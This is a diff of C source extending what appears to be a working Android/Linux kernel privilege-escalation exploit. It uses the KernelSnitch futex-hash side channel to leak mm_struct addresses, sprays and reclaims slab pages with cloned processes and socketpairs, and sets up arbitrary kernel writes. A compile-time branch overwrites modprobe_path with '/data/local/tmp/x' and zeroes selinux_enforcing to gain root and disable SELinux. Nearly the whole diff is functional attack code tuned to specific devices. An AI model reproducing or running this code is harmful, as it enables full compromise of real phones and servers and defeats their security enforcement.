@@ -1,10 +1,23 @@
 #include "common.h"
 #include "kernelsnitch/kernelsnitch.h"
 
+static uintptr_t direct_pfn(uintptr_t direct) {
+  return direct < DIRECT_MAP_BASE ? 0 : (direct - DIRECT_MAP_BASE) >> PAGE_SHIFT;
+}
+
 static struct kernelsnitch_shared_state *ks;
 static size_t mm_objs_per_slab;
 static unsigned char *skb_buf;
 static int reclaim_sv[2] = {-1, -1};
+/* Keep earlier reclaim socketpairs open so their queued skb fragments stay
+ * pinned instead of flooding the order-3 buddy lists right before the next
+ * fresh payload page must be reclaimed. */
+#define MAX_RETIRED_RECLAIM_SV 128
+static int retired_reclaim_sv[MAX_RETIRED_RECLAIM_SV][2];
+static size_t retired_reclaim_count;
+#define SKB_RECLAIM_SOCKET_PAIRS 8
+static int extra_reclaim_sv[SKB_RECLAIM_SOCKET_PAIRS - 1][2];
+static size_t extra_reclaim_count;
 #if defined(APP_CONTROLLED_MM_GROUP_RECLAIM) && \
     APP_CONTROLLED_MM_GROUP_RECLAIM
 static int controlled_reclaim_sv[S918_RECLAIM_SOCKET_PAIRS - 1][2];
@@ -153,6 +166,8 @@ static const uintptr_t slide_bank_offsets[] = {
   SLIDE_P0_OFFSET_CANDIDATES
 };
 static uintptr_t slide_bank_payload_base;
+int rmg_modprobe_mode;
+uintptr_t rmg_fops_target_delta;
 static uintptr_t slide_bank_parents[SLIDE_BANK_SLOTS];
 static uintptr_t slide_bank_targets[SLIDE_BANK_SLOTS];
 static size_t slide_bank_lock_off = SLIDE_BANK_LOCK_OFF;
@@ -287,10 +302,65 @@ uintptr_t slide_oracle_parent;
 uintptr_t slide_oracle_target;
 uintptr_t p0_gate_page_struct;
 uintptr_t p0_probe_page_struct;
+int p0_gate_pipe_index = -1;
 #if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
 uintptr_t fops_data_probe_addr;
 int fops_data_probe_active;
 int data_alias_uses_slide = 1;
+/* Base of the slab page that already hosted a leaked current->mm.  The
+ * direct-map offset is randomized per boot on some targets (arm64 linear
+ * region KASLR), so a fixed absolute identity window is not portable: the
+ * page-shaping stages instead recentre their search on this page. */
+uintptr_t ks_mm_window_hint;
+
+/* The pipe-oracle stage may run in a forked child, so the hint has to cross
+ * that process boundary: persist it next to the exploit binary. */
+static void ks_mm_hint_path(char *buf, size_t len) {
+  const char *dir = getenv("CVE43499_TMPDIR");
+  if (!dir || !*dir) {
+    dir = "/data/local/tmp";
+  }
+  snprintf(buf, len, "%s/.ks_mm_hint", dir);
+}
+
+void ks_mm_hint_save(uintptr_t value) {
+  char path[256];
+  ks_mm_hint_path(path, sizeof(path));
+  int fd = open(path, O_WRONLY | O_CREAT | O_TRUNC, 0600);
+  if (fd < 0) {
+    return;
+  }
+  char line[32];
+  int n = snprintf(line, sizeof(line), "%016zx\n", value);
+  ssize_t ignored = write(fd, line, (size_t)n);
+  (void)ignored;
+  fsync(fd);
+  close(fd);
+}
+
+uintptr_t ks_mm_hint_load(void) {
+  char path[256];
+  ks_mm_hint_path(path, sizeof(path));
+  int fd = open(path, O_RDONLY, 0);
+  if (fd < 0) {
+    return 0;
+  }
+  char line[32];
+  ssize_t n = read(fd, line, sizeof(line) - 1);
+  close(fd);
+  if (n <= 0) {
+    return 0;
+  }
+  line[n] = 0;
+  return (uintptr_t)strtoull(line, NULL, 16);
+}
+
+void ks_mm_hint_clear(void) {
+  char path[256];
+  ks_mm_hint_path(path, sizeof(path));
+  unlink(path);
+  ks_mm_window_hint = 0;
+}
 #endif
 int data_addr_canonical;
 char ashmem_path[256] = "/dev/ashmem";
@@ -816,8 +886,46 @@ void kill_child(pid_t child) {
   if (child <= 0) {
     return;
   }
-  SYSCHK(kill(child, SIGKILL));
-  SYSCHK(waitpid(child, NULL, 0));
+  if (kill(child, SIGKILL) < 0 && errno != ESRCH) {
+    pr_warning("kill child %d failed errno=%d\n", (int)child, errno);
+  }
+  for (;;) {
+    pid_t waited = waitpid(child, NULL, 0);
+    if (waited < 0) {
+      if (errno == EINTR) {
+        continue;
+      }
+      break; /* ECHILD: child already reaped, nothing to do */
+    }
+    break;
+  }
+}
+
+/* Reap every process spawned for a page-prepare batch. The early pre-scan
+ * cleanup only kills pre/post/spray; failure paths must also reap prepare_ctx
+ * and the leak child, otherwise SIGKILL'd children that slipped past waitpid
+ * accumulate as detached session leaders (observed ~1268 orphans on q6q). */
+static void reap_all_prepare_ctx(void) {
+  for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
+    kill_child(prepare_ctx.childs[i]);
+    prepare_ctx.childs[i] = -1;
+  }
+  for (size_t i = 0; i < spray_ctx.mm_cnt; i++) {
+    kill_child(spray_ctx.childs[i]);
+    spray_ctx.childs[i] = -1;
+  }
+  for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
+    kill_child(pre_ctx.childs[i]);
+    pre_ctx.childs[i] = -1;
+  }
+  for (size_t i = 0; i < post_ctx.mm_cnt; i++) {
+    kill_child(post_ctx.childs[i]);
+    post_ctx.childs[i] = -1;
+  }
+  if (child_leak > 0) {
+    kill_child(child_leak);
+    child_leak = -1;
+  }
 }
 
 void close_reclaim_sockets(void) {
@@ -838,6 +946,41 @@ void close_reclaim_sockets(void) {
       close(reclaim_sv[i]);
       reclaim_sv[i] = -1;
     }
+  }
+}
+
+static void retire_one_reclaim_pair(int fd0, int fd1) {
+  if (fd0 < 0 && fd1 < 0) {
+    return;
+  }
+  if (retired_reclaim_count >= MAX_RETIRED_RECLAIM_SV) {
+    if (retired_reclaim_sv[0][0] >= 0) {
+      close(retired_reclaim_sv[0][0]);
+    }
+    if (retired_reclaim_sv[0][1] >= 0) {
+      close(retired_reclaim_sv[0][1]);
+    }
+    memmove(&retired_reclaim_sv[0][0], &retired_reclaim_sv[1][0],
+            (MAX_RETIRED_RECLAIM_SV - 1) * sizeof(retired_reclaim_sv[0]));
+    retired_reclaim_count = MAX_RETIRED_RECLAIM_SV - 1;
+  }
+  retired_reclaim_sv[retired_reclaim_count][0] = fd0;
+  retired_reclaim_sv[retired_reclaim_count][1] = fd1;
+  retired_reclaim_count++;
+}
+
+static void retire_reclaim_sockets(void) {
+  retire_one_reclaim_pair(reclaim_sv[0], reclaim_sv[1]);
+  reclaim_sv[0] = -1;
+  reclaim_sv[1] = -1;
+  for (size_t i = 0; i < extra_reclaim_count; i++) {
+    retire_one_reclaim_pair(extra_reclaim_sv[i][0], extra_reclaim_sv[i][1]);
+    extra_reclaim_sv[i][0] = -1;
+    extra_reclaim_sv[i][1] = -1;
+  }
+  extra_reclaim_count = 0;
+  if (retired_reclaim_count) {
+    pr_info("reclaim sockets retained=%zu\n", retired_reclaim_count);
   }
 }
 
@@ -954,6 +1097,13 @@ static uintptr_t controlled_mm_match_page(
     if (matches == state->collisions) {
       found = candidate;
       count++;
+    }
+  }
+  if (count != 1) {
+    static size_t diag_hits;
+    if (diag_hits++ < 24) {
+      pr_info("controlled mm hint page base=%016zx matches=%zu collisions=%zu\n",
+              base, count, state->collisions);
     }
   }
   return count == 1 ? found : (uintptr_t)-1;
@@ -1164,8 +1314,559 @@ static int controlled_mm_leak(size_t cpu_count, uintptr_t hint,
 #endif
 }
 
+
+/* Fast allocator for the 34-object order-3 mm_struct slab.
+ *
+ * The scan-per-object route cannot fill a slab on this build: one KSNITCH scan
+ * takes seconds, and during that window the slab's remaining free slots are
+ * taken by other processes' mm_struct allocations, so every new leak lands in
+ * a fresh 32K page (measured: hint page matches=0 on every attempt).
+ *
+ * So split allocation from location: clone `batch` children back to back (their
+ * mm_structs are kmalloc'd by dup_mm in this context, so they pack into one
+ * slab), park them, then let each child run its own KSNITCH pass and hand back
+ * only the resolved address.  One state is alive at a time because a single
+ * KernelSnitch state reserves 64G of virtual address space.
+ */
+#define BURST_MM_COLLISIONS_MAX 8
+
+struct burst_mm_ctl {
+  volatile int go;
+  volatile int done;
+  volatile int ok;
+  volatile int stage; /* 0 none, 1 setup failed, 2 no collisions, 3 resolve failed */
+  volatile size_t collisions;
+  size_t futex_addrs[BURST_MM_COLLISIONS_MAX];
+  volatile size_t mm;
+};
+
+/* Pure hash math, no measurement: a candidate mm_struct address is the answer
+ * when every observed colliding futex address hashes onto the same bucket with
+ * it.  Done in the parent because bruteforce run from inside the measured
+ * process itself never resolves on this build. */
+#define BURST_CONSENSUS_MAX 8
+#define BURST_CONSENSUS_MIN 4
+
+/* The leak's last reported address is not reliable (the fallback pass tops the
+ * set up to the requested count), so a candidate only has to line up n-1 of the
+ * n futex addresses. That leaves a handful of chance hits per child over the
+ * whole window, which the cross-child vote below filters out. */
+/* Cheap reject: two addresses landing in the same bucket already trims the
+ * candidate set by 1/2048; over ~180M aligned addresses that is the difference
+ * between a second and an hour. */
+static int burst_cand_prefilter(const struct burst_mm_ctl *c, uintptr_t cand) {
+  if (c->collisions < 3) {
+    return 0;
+  }
+  return futex_hash(c->futex_addrs[0], cand) ==
+         futex_hash(c->futex_addrs[1], cand);
+}
+
+static size_t burst_cand_score(const struct burst_mm_ctl *c, uintptr_t cand) {
+  size_t hash0;
+  size_t matched = 0;
+  size_t i;
+
+  if (c->collisions < 2) {
+    return 0;
+  }
+  hash0 = futex_hash(c->futex_addrs[0], cand);
+  for (i = 0; i < c->collisions; ++i) {
+    if (futex_hash(c->futex_addrs[i], cand) == hash0) {
+      ++matched;
+    }
+  }
+  return matched;
+}
+
+static int burst_cand_match(const struct burst_mm_ctl *c, uintptr_t cand) {
+  if (c->collisions < 3) {
+    return 0;
+  }
+  return burst_cand_score(c, cand) == c->collisions;
+}
+
+/*
+ * Nothing in the payload tells us the mm_struct cache geometry, and getting it
+ * wrong silently moves every object off the candidate grid (the second object
+ * of a 4K slab sits 0x3c0 in, which is not a multiple of 0x3c0 from a 32K
+ * base). Sweep every plausible slab order and let child agreement decide:
+ * a chance hit needs every futex collision to line up, so only the real page
+ * can satisfy several independent children at once.
+ */
+
+/* --- hash calibration probe ---------------------------------------------
+ * The leak only tells us that four user addresses share one kernel futex
+ * bucket; it does not tell us how large that bucket array is.  Masking with
+ * the wrong size makes the true mm_struct unreachable, which is exactly the
+ * "zero matches over the whole window" symptom.  Try every plausible size on
+ * a small window and report how many candidates each accepts. */
+static void burst_hashsize_probe(const struct burst_mm_ctl *c)
+{
+  static const unsigned long sizes[] = {64, 128, 256, 512, 1024, 2048, 4096, 8192};
+  const uintptr_t win_end = KERNELSNITCH_IDENTITY_START + (16ULL << 30);
+  size_t s;
+
+  for (s = 0; s < sizeof(sizes) / sizeof(sizes[0]); ++s) {
+    uintptr_t slab;
+    size_t hits = 0;
+    uintptr_t first = 0;
+
+    futex_hashsize = sizes[s];
+    for (slab = KERNELSNITCH_IDENTITY_START; slab < win_end;
+         slab += (KS_PAGE_SIZE << 3)) {
+      size_t j;
+
+      for (j = 0; j < (KS_PAGE_SIZE << 3) / MM_STRUCT_SZ; ++j) {
+        uintptr_t cand = slab + j * MM_STRUCT_SZ;
+
+        if (burst_cand_match(c, cand)) {
+          if (!hits) {
+            first = cand;
+          }
+          ++hits;
+        }
+      }
+    }
+    pr_info("burst probe hashsize=%lu hits=%zu first=%016zx\n", sizes[s], hits,
+            first);
+  }
+  futex_init();
+}
+
+/* Scan one child's collision set over the whole direct map and return the
+ * first candidate address whose hash bucket explains every observed futex. */
+/* Full 32-bit bucket hash: one pass then answers "for which power-of-two bucket
+ * count do all leaked addresses agree", instead of re-scanning per size. */
+static uint32_t burst_hash_wordorder(const struct burst_mm_ctl *c, uintptr_t cand,
+                                     size_t i, int swap)
+{
+  futex_key_t key;
+
+  key.private.mm = swap ? (void *)(c->futex_addrs[i] & ~KS_PAGE_MASK)
+                        : (void *)cand;
+  key.private.address = swap ? cand : (c->futex_addrs[i] & ~KS_PAGE_MASK);
+  key.private.offset = (unsigned int)(c->futex_addrs[i] & KS_PAGE_MASK);
+  return futex_hash_no_trunc(&key);
+}
+
+static size_t burst_cand_common_bits(const struct burst_mm_ctl *c, uintptr_t cand,
+                                     int swap)
+{
+  uint32_t h0 = 0, x = 0;
+  size_t i;
+
+  for (i = 0; i < c->collisions; ++i) {
+    uint32_t h = burst_hash_wordorder(c, cand, i, swap);
+
+    if (!i)
+      h0 = h;
+    else
+      x |= h ^ h0;
+  }
+  return x ? (size_t)__builtin_ctz(x) : 32;
+}
+
+static uintptr_t burst_scan_kid(const struct burst_mm_ctl *c, uintptr_t from,
+                                uintptr_t to, size_t stride, size_t limit) {
+  uintptr_t a, best_addr = 0;
+  size_t best = 0, pre = 0;
+  size_t hist[33];
+  uint32_t h[16];
+  size_t n = c->collisions;
+  size_t i;
+
+  (void)stride;
+  (void)limit;
+  if (n > 16)
+    n = 16;
+  memset(hist, 0, sizeof(hist));
+  for (a = from & ~(uintptr_t)63; a < to; a += 64) {
+    uint32_t h0, h1, x = 0;
+    size_t k;
+
+    h0 = burst_hash_wordorder(c, a, 0, 0);
+    h1 = burst_hash_wordorder(c, a, 1, 0);
+    if (((h0 ^ h1) & 0x3ff) != 0)
+      continue;
+    ++pre;
+    for (i = 2; i < n; ++i) {
+      h[i] = burst_hash_wordorder(c, a, i, 0);
+      x |= h[i] ^ h0;
+    }
+    k = x ? (size_t)__builtin_ctz(x) : 32;
+    ++hist[k];
+    if (k > best) {
+      best = k;
+      best_addr = a;
+      pr_info("burst bits k=%zu at=%016zx\n", k, (size_t)a);
+    }
+  }
+  pr_info("burst scan pre=%zu bestk=%zu at=%016zx\n", pre, best,
+          (size_t)best_addr);
+  pr_info("burst scan hist:");
+  for (i = 8; i <= 24; ++i)
+    pr_info(" %zu:%zu", i, hist[i]);
+  pr_info("\n");
+  return best >= 11 ? best_addr : 0;
+}
+
+/* Find the first matching mm address of child c inside [lo,hi). */
+static uintptr_t burst_find_near(const struct burst_mm_ctl *c, uintptr_t lo,
+                                uintptr_t hi) {
+  uintptr_t a;
+
+  for (a = lo & ~(uintptr_t)63; a < hi; a += 64) {
+    if (burst_cand_match(c, a)) {
+      return a;
+    }
+  }
+  return 0;
+}
+
+/*
+ * Locate the slab that holds every leaked mm_struct.
+ *
+ * Each child owns its own mm_struct, so they sit at *different* offsets inside
+ * one contiguous slab - matching a single candidate address against all
+ * children can therefore never succeed.  The earlier implementation did exactly
+ * that and reported score=0 even with a perfect collision set.
+ *
+ * Anchor on the first child (full-window scan, cheap because a false match has
+ * to satisfy every futex at once), then look for the remaining children in a
+ * narrow neighbourhood: dup_mm allocates them consecutively, so they land in
+ * the same slab or the adjacent one.
+ */
+static uintptr_t burst_locate_slab_anchor(const struct burst_mm_ctl *ctl,
+                                         const int *okids, size_t nok,
+                                         int anchor_id, uintptr_t win_bytes,
+                                         size_t *score_out) {
+  const uintptr_t win_start = KERNELSNITCH_IDENTITY_START;
+  const uintptr_t win_end = KERNELSNITCH_IDENTITY_START + win_bytes;
+  const size_t per_slab = ORDER3_SIZE / MM_STRUCT_SZ;
+  uintptr_t anchor, base;
+  char seen[512];
+  size_t inside = 0, tried = 0, k, j;
+
+  *score_out = 0;
+  if (per_slab > sizeof(seen))
+    return 0;
+  futex_hashsize = 2048;
+  anchor = burst_scan_kid(&ctl[anchor_id], win_start, win_end, 64, 1);
+  if (!anchor) {
+    pr_info("burst anchor=none win=%zuGB\n", (size_t)(win_bytes >> 30));
+    return 0;
+  }
+  base = anchor & ~(uintptr_t)(ORDER3_SIZE - 1);
+  memset(seen, 0, per_slab);
+  for (k = 0; k < nok && tried < 12; ++k) {
+    uintptr_t a;
+
+    if (okids[k] == anchor_id)
+      continue;
+    a = burst_find_near(&ctl[okids[k]], base, base + ORDER3_SIZE);
+    if (!a)
+      continue;
+    ++tried;
+    j = (a - base) / MM_STRUCT_SZ;
+    if (j < per_slab && !seen[j]) {
+      seen[j] = 1;
+      ++inside;
+    }
+  }
+  pr_info("burst anchor=%016zx kid=%d group=%zu/%zu win=%zuGB\n",
+          (size_t)anchor, anchor_id, inside + 1, tried + 1,
+          (size_t)(win_bytes >> 30));
+  if (inside + 1 < 6)
+    return 0;
+  *score_out = inside + 1;
+  return base;
+}
+
+static size_t burst_fill_slab(const struct burst_mm_ctl *ctl, const int *okids,
+                              size_t nok, const pid_t *children, uintptr_t base,
+                              int *chosen_fds, size_t batch, size_t *dups) {
+  size_t filled = 0, i, j;
+
+  *dups = 0;
+  for (i = 0; i < nok; ++i) {
+    int id = okids[i];
+    uintptr_t mm = 0;
+    size_t slot;
+    int fd;
+
+    for (j = 0; j < batch; ++j) {
+      uintptr_t cand = base + j * MM_STRUCT_SZ;
+
+      if (burst_cand_match(&ctl[id], cand)) {
+        mm = cand;
+        break;
+      }
+    }
+    if (!mm)
+      continue;
+    slot = (mm - base) / MM_STRUCT_SZ;
+    if (slot >= batch)
+      continue;
+    if (chosen_fds[slot] >= 0) {
+      ++*dups;
+      continue;
+    }
+    fd = open_memfd(children[id]);
+    if (fd <= 0)
+      continue;
+    chosen_fds[slot] = fd;
+    ++filled;
+  }
+  return filled;
+}
+
+static pid_t burst_mm_clone(struct burst_mm_ctl *ctl, size_t cpu_count) {
+  pid_t child = SYSCHK(syscall(SYS_clone, SIGCHLD, NULL, NULL, NULL, 0));
+
+  if (child == 0) {
+    SYSCHK(prctl(PR_SET_PDEATHSIG, SIGKILL));
+    if (getppid() == 1) {
+      _exit(0);
+    }
+    pin_to_core(CORE);
+    for (;;) {
+      struct kernelsnitch_shared_state *state;
+
+      /* sleep, do not spin: 34 parked children busy-waiting on one core would
+       * wreck the timing measurements of whichever child is scanning. */
+      while (!ctl->go) {
+        syscall(SYS_futex, (int *)&ctl->go, FUTEX_WAIT, 0, NULL, NULL, 0);
+      }
+      ctl->done = 0;
+      ctl->ok = 0;
+      ctl->stage = 1;
+      state = kernelsnitch_setup(MM_STRUCT_SZ, MM_ORDER, cpu_count,
+                                 S918_KSNITCH_FULL_COLLISIONS, 0, 0);
+      if (state) {
+        ctl->stage = 2;
+        kernelsnitch_find_collisions(state);
+        if (kernelsnitch_found_collisions(state)) {
+          size_t n = state->collisions;
+
+          if (n <= BURST_MM_COLLISIONS_MAX) {
+            size_t k;
+
+            for (k = 0; k < n; ++k) {
+              ctl->futex_addrs[k] = state->futex_addrs[k];
+            }
+            ctl->collisions = n;
+            ctl->ok = 1;
+            ctl->stage = 0;
+          }
+          state->state = KERNELSNITCH_MM_NOT_FOUND;
+        } else {
+          state->state = KERNELSNITCH_MM_NOT_FOUND;
+        }
+        kernelsnitch_cleanup(state);
+      }
+      ctl->done = 1;
+      ctl->go = 0;
+    }
+  }
+  return child;
+}
+
+static int burst_mm_run_pass(struct burst_mm_ctl *ctl, size_t wait_ms) {
+  size_t waited = 0;
+
+  ctl->done = 0;
+  __atomic_store_n(&ctl->go, 1, __ATOMIC_SEQ_CST);
+  syscall(SYS_futex, (int *)&ctl->go, FUTEX_WAKE, 1, NULL, NULL, 0);
+  while (!__atomic_load_n(&ctl->done, __ATOMIC_SEQ_CST)) {
+    if (waited >= wait_ms) {
+      return 0;
+    }
+    usleep(1000);
+    ++waited;
+  }
+  return 1;
+}
+
+static int collect_controlled_mm_group_burst(size_t cpu_count,
+                                             uintptr_t *base_out,
+                                             int *chosen_fds) {
+  const size_t batch = ORDER3_SIZE / MM_STRUCT_SZ;
+  /* A slab that is already half used can only take part of our clones, so ask
+   * for twice as many children and keep the page that holds 34 of them. */
+  /* Three slabs' worth: even if the first slab is half used by the system,
+   * at least one of them ends up entirely owned by our clones. */
+  const size_t spare = batch * 3;
+  const size_t passes = 3;
+  for (size_t z = 0; z < batch; ++z)
+    chosen_fds[z] = -1;
+  struct burst_mm_ctl *ctl = mmap(0, sizeof(*ctl) * spare,
+                                  PROT_READ | PROT_WRITE,
+                                  MAP_ANON | MAP_SHARED, -1, 0);
+  pid_t children[spare];
+  int fds[spare];
+  uintptr_t mms[spare];
+  int ok[spare];
+  int kids[BURST_CONSENSUS_MAX];
+  size_t nkids = 0;
+  uintptr_t base = 0;
+  size_t filled = 0;
+  size_t score = 0;
+  int order = -1;
+  size_t i;
+  int rc = 0;
+
+  if (ctl == MAP_FAILED) {
+    SYSCHK(-1);
+  }
+  memset(ctl, 0, sizeof(*ctl) * spare);
+  for (i = 0; i < spare; ++i) {
+    fds[i] = -1;
+    mms[i] = 0;
+    ok[i] = 0;
+    children[i] = -1;
+    chosen_fds[i] = -1;
+  }
+
+  pin_to_core(CORE);
+  futex_init();
+  pr_info("burst mm group objects=%zu cloning\n", batch);
+
+  /* Back-to-back clone: every mm_struct here is allocated by dup_mm in this
+   * context, so the objects land consecutively inside one order-3 slab. */
+  for (i = 0; i < spare; ++i) {
+    children[i] = burst_mm_clone(&ctl[i], cpu_count);
+    if (children[i] <= 0) {
+      pr_warning("burst mm clone failed index=%zu\n", i);
+      goto cleanup;
+    }
+  }
+  pr_info("burst mm cloned=%zu\n", spare);
+
+  /* Each child only collects its collision set; locating the objects is a
+   * parent-side job, because the bruteforce needs the shared futex table. */
+  for (i = 0; i < spare; ++i) {
+    size_t pass;
+
+    for (pass = 0; pass < passes; ++pass) {
+      if (!burst_mm_run_pass(&ctl[i], 240000)) {
+        pr_warning("burst mm pass timeout index=%zu\n", i);
+        break;
+      }
+      if (ctl[i].ok && ctl[i].collisions) {
+        ok[i] = 1;
+        break;
+      }
+    }
+    if (!ok[i]) {
+      pr_warning("burst mm leak failed index=%zu stage=%d collisions=%zu\n", i,
+                 ctl[i].stage, ctl[i].collisions);
+    } else {
+      pr_info("burst mm obj index=%zu collisions=%zu stage=%d\n", i,
+              ctl[i].collisions, ctl[i].stage);
+    }
+  }
+  {
+    size_t leaked = 0;
+
+    for (i = 0; i < spare; ++i) {
+      leaked += ok[i];
+    }
+    pr_info("burst mm leaked=%zu/%zu\n", leaked, spare);
+  }
+
+  {
+    int okids[spare];
+    size_t nok = 0, dups = 0;
+    size_t a;
+    static const uintptr_t wins[2] = {64ULL << 30, 256ULL << 30};
+
+    for (i = 0; i < spare; ++i) {
+      if (ok[i])
+        okids[nok++] = (int)i;
+    }
+    if (nok < 3) {
+      pr_warning("burst mm too few kids ok=%zu\n", nok);
+      goto cleanup;
+    }
+    /* The first clone usually lands in a half-empty slab; a later one lands in
+     * a slab we own end to end. Try both the first and the middle clone. */
+    for (a = 0; a < 4 && !rc; ++a) {
+      /* Try several independently-placed slabs: the first clone often lands in
+       * a slab that still holds foreign mm_structs, and each extra anchor is a
+       * cheap second chance at owning an order-3 slab end to end. */
+      static const size_t anchor_den[4] = {0, 4, 2, 0};
+      int anchor_id = a == 3 ? okids[nok - 1] : okids[(nok - 1) * anchor_den[a] / 4];
+      size_t w;
+
+      (void)nkids;
+      for (w = 0; w < 2 && !rc; ++w) {
+        base = burst_locate_slab_anchor(ctl, okids, nok, anchor_id, wins[w],
+                                        &score);
+        if (!base)
+          continue;
+        filled = burst_fill_slab(ctl, okids, nok, children, base, chosen_fds,
+                                 batch, &dups);
+        pr_info("burst mm result filled=%zu/%zu base=%016zx score=%zu "
+                "dups=%zu anchor=%d\n",
+                filled, batch, base, score, dups, anchor_id);
+        if (filled == batch &&
+            controlled_mm_zone_of(base) != CONTROLLED_MM_DMA32) {
+          *base_out = base;
+          pr_info("controlled mm group full group=burst base=%016zx zone=%s\n",
+                  base, controlled_mm_zone_name(controlled_mm_zone_of(base)));
+          rc = 1;
+        } else {
+          for (i = 0; i < batch; ++i) {
+            if (chosen_fds[i] > 0) {
+              close(chosen_fds[i]);
+              chosen_fds[i] = -1;
+            }
+          }
+          filled = 0;
+        }
+        break;
+      }
+      if (!rc && nok < 2)
+        break;
+    }
+  }
+
+cleanup:
+  for (i = 0; i < spare; ++i) {
+    if (children[i] > 0) {
+      SYSCHK(kill(children[i], SIGKILL));
+    }
+    if (fds[i] > 0) {
+      SYSCHK(close(fds[i]));
+    }
+  }
+  if (!rc) {
+    for (i = 0; i < batch; ++i) {
+      if (chosen_fds[i] > 0) {
+        close(chosen_fds[i]);
+        chosen_fds[i] = -1;
+      }
+    }
+    filled = 0;
+  }
+  for (i = 0; i < spare; ++i) {
+    if (children[i] > 0) {
+      SYSCHK(waitpid(children[i], NULL, 0));
+    }
+  }
+  munmap(ctl, sizeof(*ctl) * spare);
+  if (!rc) {
+    pr_warning("burst mm group failed filled=%zu\n", filled);
+  }
+  return rc;
+}
+
 static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
                                        int *chosen_fds) {
+#if defined(APP_BURST_MM_GROUP) && APP_BURST_MM_GROUP
+  return collect_controlled_mm_group_burst(cpu_count, base_out, chosen_fds);
+#endif
   const size_t batch = ORDER3_SIZE / MM_STRUCT_SZ;
   const size_t max_groups = 64;
   const size_t opaque_capacity = S918_PAGE_SCAN_MAX * batch;
@@ -1179,6 +1880,7 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
   size_t chosen = max_groups;
   uintptr_t hint = 0;
   unsigned long chosen_attempt = 0;
+  size_t setup_failures = 0;
   int result = 0;
 
   if (!bases || !counts || !fds || !seen || !opaque) {
@@ -1193,6 +1895,7 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
   pr_info("controlled mm group search scans=%d objects=%zu dma32_skip=%d\n",
           S918_PAGE_SCAN_MAX, batch, S918_DMA32_SKIP_SLABS);
 
+  pin_to_core(CORE);
   for (unsigned long attempt = 1;
        attempt <= S918_PAGE_SCAN_MAX && !result; ++attempt) {
     uintptr_t mm = 0;
@@ -1203,11 +1906,25 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
     int fd = controlled_mm_leak(cpu_count, hint, &mm, &hint_hit);
 
     if (fd == -2) {
+      if ((attempt & 15) == 1) {
+        pr_info("controlled mm scan attempt=%lu hint=%016zx no-collision\n",
+                attempt, hint);
+      }
       continue;
     }
     if (fd < 0) {
-      break;
+      /* kernelsnitch_setup() can fail on a re-open after a failed scan; retry
+       * a bounded number of times instead of aborting the whole 256-scan
+       * search on the first such failure. */
+      if (++setup_failures >= 8) {
+        pr_warning("controlled mm setup failed repeatedly attempts=%zu\n",
+                   setup_failures);
+        break;
+      }
+      usleep(200000);
+      continue;
     }
+    setup_failures = 0;
     if (!controlled_mm_valid(mm)) {
       SYSCHK(close(fd));
       continue;
@@ -1231,7 +1948,6 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
       hint = 0;
       continue;
     }
-    hint = base;
     for (size_t i = 0; i < group_count; ++i) {
       if (bases[i] == base) {
         group = i;
@@ -1251,10 +1967,10 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
     }
     if (seen[group * batch + slot]) {
       SYSCHK(close(fd));
-      hint = base;
       pr_info("controlled mm duplicate rejected attempt=%lu group=%zu "
               "base=%016zx slot=%zu\n",
               attempt, group, base, slot);
+      hint = base;
       continue;
     }
     seen[group * batch + slot] = 1;
@@ -1264,6 +1980,13 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
         counts[group] + 1 >= batch) {
       pr_info("controlled mm group attempt=%lu group=%zu base=%016zx slot=%zu count=%zu hint=%d\n",
               attempt, group, base, slot, counts[group], hint_hit);
+    }
+    hint = base;
+    for (size_t i = 0; i < group_count; ++i) {
+      if (counts[i] < batch && counts[i] > counts[group] &&
+          counts[i] > 0) {
+        hint = bases[i];
+      }
     }
     if (counts[group] == batch) {
       chosen = group;
@@ -1649,6 +2372,21 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
           }
 #endif
           parent = direct_to_page(direct_addr);
+          if (getenv("P0_PROBE_PAGE_SELF")) {
+            parent = direct_to_page(base);
+            pr_info("p0 probe parent self parent=%016zx\n", parent);
+          }
+          if (getenv("P0_PROBE_PARENT_ZERO")) {
+            parent = payload_base + W0_OFF;
+            pr_info("p0 probe parent zero parent=%016zx\n", parent);
+          }
+          const char *probe_pfn_env = getenv("P0_PROBE_PFN");
+          if (probe_pfn_env && *probe_pfn_env) {
+            uintptr_t probe_pfn = (uintptr_t)strtoull(probe_pfn_env, NULL, 0);
+            parent = VMEMMAP_START + probe_pfn * STRUCT_PAGE_SIZE;
+            pr_info("p0 probe pfn override=%016zx parent=%016zx\n",
+                    probe_pfn, parent);
+          }
           target = pipebuf_page_base +
                    P0_ORACLE_GATE_OBJECT_INDEX * PIPE_OBJECT_SIZE +
                    sizeof(struct user_pipe_buffer);
@@ -1747,11 +2485,32 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     APP_FOPS_REUSE_VERIFIED_PAGE
       slide_bank_parents[P0_ORACLE_PRODUCTION_SLOT] = fake_fops;
       slide_bank_targets[P0_ORACLE_PRODUCTION_SLOT] =
-          data_addr(ASHMEM_MISC_FOPS);
+          data_addr(ASHMEM_MISC_FOPS + rmg_fops_target_delta);
 #endif
     } else {
+#if defined(APP_MODPROBE_HIJACK) && APP_MODPROBE_HIJACK
+      /* "/data/local/tmp/x" == 2f 64 61 74 61 2f 6c 6f | 63 61 6c 2f 74 6d
+       * 70 2f | 78 00 ...  plus one selinux_enforcing=0 write. */
+      uintptr_t mp = data_addr(MODPROBE_PATH_OFF);
+      if (!rmg_modprobe_mode) {
+        slide_bank_parents[0] = fake_fops;
+        slide_bank_targets[0] = data_addr(ASHMEM_MISC_FOPS);
+        mp = 0;
+      }
+      if (mp) {
+      slide_bank_parents[0] = 0x6f6c2f617461642fULL;
+      slide_bank_targets[0] = mp;
+      slide_bank_parents[1] = 0x2f706d742f6c6163ULL;
+      slide_bank_targets[1] = mp + 8;
+      slide_bank_parents[2] = 0x0000000000000078ULL;
+      slide_bank_targets[2] = mp + 16;
+      slide_bank_parents[3] = 0;
+      slide_bank_targets[3] = data_addr(SELINUX_ENFORCING_OFF);
+      }
+#else
       slide_bank_parents[0] = fake_fops;
